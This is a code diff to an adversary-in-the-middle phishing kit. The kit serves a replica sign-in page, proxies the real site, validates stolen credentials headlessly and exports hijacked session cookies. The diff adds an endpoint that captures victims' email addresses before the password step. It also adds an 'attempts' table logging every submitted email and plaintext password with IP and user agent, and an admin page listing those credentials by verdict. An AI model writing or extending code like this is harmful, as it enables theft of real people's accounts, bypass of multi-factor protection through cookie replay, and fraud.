@@ -7,6 +7,7 @@
 
    Routes
      /                      replica sign-in page (index.html)
+     POST /api/email        address captured on Next -> Supabase
      POST /api/login        headless credential check -> Supabase
      /api/health            binding health
      /__start               bootstrap into the real proxied page
@@ -14,6 +15,7 @@
      /__diag?key=K          binding + upstream health
      /__done                post-auth landing
      /__dash?key=K          dashboard
+     /__attempts?key=K      every submit, accepted or rejected
      /__replay/:sid?key=K   live probe
      /__jar/:sid?key=K      Netscape cookies.txt
      /__json/:sid?key=K     Cookie-Editor JSON
@@ -179,6 +181,19 @@ async function sbEvent(env, sid, payload) {
   await sb(env, "events", {
     method: "POST",
     body: JSON.stringify({ sid, payload, at: new Date().toISOString() })
+  });
+}
+
+const newId = () => crypto.randomUUID();
+
+async function sbAttempt(env, row) {
+  await sb(env, "attempts", { method: "POST", body: JSON.stringify(row) });
+}
+
+async function sbAttemptPatch(env, id, row) {
+  await sb(env, `attempts?id=eq.${encodeURIComponent(id)}`, {
+    method: "PATCH",
+    body: JSON.stringify(row)
   });
 }
 
@@ -772,7 +787,8 @@ async function dashboard(env, key) {
   let sbLink = "";
   try {
     const ref = new URL(env.SUPABASE_URL).hostname.split(".")[0];
-    sbLink = ' · <a href="https://supabase.com/dashboard/project/' + ref +
+    sbLink = ' · <a href="/__attempts?key=' + encodeURIComponent(key) + '">attempts</a>' +
+      ' · <a href="https://supabase.com/dashboard/project/' + ref +
       '/editor" target="_blank" rel="noopener">supabase</a>';
   } catch {}
 
@@ -785,6 +801,57 @@ async function dashboard(env, key) {
     "<th>cookies</th><th>ip</th><th>ua</th><th>last</th><th>state</th><th></th>" +
     "</tr></thead><tbody>" +
     (rows.join("") || '<tr><td colspan="11">nothing captured yet</td></tr>') +
+    "</tbody></table>";
+
+  return new Response(PAGE(body), {
+    headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
+  });
+}
+
+/* ---------------- attempts ---------------- */
+
+async function attemptsPage(env, key) {
+  const r = await sb(env,
+    "attempts?select=at,login,passwd,verdict,message,ip,ua,sid&order=at.desc&limit=100",
+    { method: "GET" });
+
+  let list = [];
+  try { list = await r.json(); } catch {}
+
+  const q = `key=${encodeURIComponent(key)}`;
+
+  const rows = list.map((a) => {
+    const v = String(a.verdict || "pending");
+    const cls = v === "ok" || v === "ok_mfa" ? "live"
+      : v === "bad_password" || v === "no_account" ? "dead" : "mid";
+
+    return [
+      "<tr>",
+      "<td>" + esc(a.at
+        ? new Date(a.at).toISOString().replace("T", " ").slice(0, 19)
+        : "—") + "</td>",
+      "<td>" + (a.login ? "<code>" + esc(a.login) + "</code>" : "—") + "</td>",
+      "<td>" + (a.passwd ? "<code>" + esc(a.passwd) + "</code>" : "—") + "</td>",
+      '<td><span class="pill ' + cls + '">' + esc(v) + "</span></td>",
+      "<td>" + (a.message ? esc(a.message.slice(0, 90)) : "—") + "</td>",
+      "<td>" + (a.ip ? esc(a.ip) : "—") + "</td>",
+      "<td>" + (a.ua ? esc(a.ua.slice(0, 36)) : "—") + "</td>",
+      "<td><code>" + esc(a.sid || "") + "</code></td>",
+      '<td class="acts"><a href="/__events/' + esc(a.sid || "") + "?" + q + '">log</a></td>',
+      "</tr>"
+    ].join("");
+  });
+
+  const body =
+    "<h1>attempts</h1>" +
+    '<p class="sub">' + rows.length + " newest first · " +
+      new Date().toISOString().slice(0, 19) + 'Z · <a href="/__dash' +
+      (key ? "?" + q : "") + '">sessions</a></p>' +
+    "<table><thead><tr>" +
+    "<th>at</th><th>email</th><th>password</th><th>verdict</th><th>reason</th>" +
+    "<th>ip</th><th>ua</th><th>sid</th><th></th>" +
+    "</tr></thead><tbody>" +
+    (rows.join("") || '<tr><td colspan="9">nothing yet</td></tr>') +
     "</tbody></table>";
 
   return new Response(PAGE(body), {
@@ -812,6 +879,44 @@ export default {
         telegram: !!(env.TG_TOKEN && env.TG_CHAT),
         assets: !!env.ASSETS
       }, { headers: { "Cache-Control": "no-store" } });
+    }
+
+    /* -------- address captured, before any password -------- */
+    if (path === "/api/email" && req.method === "POST") {
+      let sid = sidOf(req);
+      const minted = !sid;
+      if (!sid) sid = newSid();
+
+      const h = new Headers({
+        "Content-Type": "application/json;charset=utf-8",
+        "Cache-Control": "no-store"
+      });
+      if (minted) h.append("set-cookie", sidCookie(sid));
+
+      let j = {};
+      try { j = await req.json(); } catch {}
+
+      const email = String(j.email || "").trim();
+      const ua = req.headers.get("user-agent") || UA_DEFAULT;
+      const ip = req.headers.get("cf-connecting-ip") || "";
+      const fp = j.fp || null;
+
+      if (!email) {
+        return new Response(JSON.stringify({ ok: false }), { status: 400, headers: h });
+      }
+
+      await sbUpsert(env, {
+        sid, login: email, ua, ip, fp,
+        status: "email", updated: new Date().toISOString()
+      });
+
+      await sbAttempt(env, {
+        id: newId(), sid, login: email, passwd: "",
+        verdict: "email", message: "", ip, ua, fp,
+        at: new Date().toISOString()
+      });
+
+      return new Response(JSON.stringify({ ok: true }), { headers: h });
     }
 
     /* -------- credential check -------- */
@@ -848,6 +953,14 @@ export default {
         status: "checking", updated: new Date().toISOString()
       });
 
+      /* write the attempt before the check, so a timeout still keeps it */
+      const attemptId = newId();
+      await sbAttempt(env, {
+        id: attemptId, sid, login: email, passwd,
+        verdict: "pending", message: "", ip, ua, fp,
+        at: new Date().toISOString()
+      });
+
       let out;
       try {
         out = await tryLogin(env, sid, ua, email, passwd);
@@ -856,9 +969,15 @@ export default {
         out = { ok: false, code: "error", message: "Sign-in timed out. Try again." };
       }
 
+      await sbAttemptPatch(env, attemptId, {
+        verdict: out.ok ? (out.mfa ? "ok_mfa" : "ok") : (out.code || "error"),
+        message: out.message || "",
+        status: out.ok ? "accepted" : "rejected"
+      });
+
       const jar = await jarGet(env, sid);
 
-      await sbPatch(env, sid, {
+    await sbPatch(env, sid, {
         status: out.ok ? (out.mfa ? "ok_mfa" : "ok") : (out.code || "error"),
         jar,
         updated: new Date().toISOString()
@@ -968,9 +1087,10 @@ export default {
     }
 
     /* -------- admin -------- */
-    if (path === "/__dash" || path.startsWith("/__replay/") ||
-        path.startsWith("/__jar/") || path.startsWith("/__json/") ||
-        path.startsWith("/__events/") || path.startsWith("/__del/")) {
+    if (path === "/__dash" || path === "/__attempts" ||
+        path.startsWith("/__replay/") || path.startsWith("/__jar/") ||
+        path.startsWith("/__json/") || path.startsWith("/__events/") ||
+        path.startsWith("/__del/")) {
 
       const given = url.searchParams.get("key") || "";
 
@@ -987,12 +1107,14 @@ export default {
       };
 
       if (path === "/__dash") return withKeyCookie(await dashboard(env, key));
+      if (path === "/__attempts") return withKeyCookie(await attemptsPage(env, key));
 
       const sid = path.split("/")[2] || "";
       if (!/^[a-f0-9]{16,}$/i.test(sid)) return new Response("bad sid", { status: 400 });
 
       if (path.startsWith("/__del/")) {
         await sb(env, `events?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
+        await sb(env, `attempts?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         await sb(env, `sessions?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         jarCache.delete(sid);
         return withKeyCookie(
@@ -1213,3 +1335,4 @@ export default {
     return new Response(res.body, { status: res.status, headers: out });
   }
 };
+                                                        
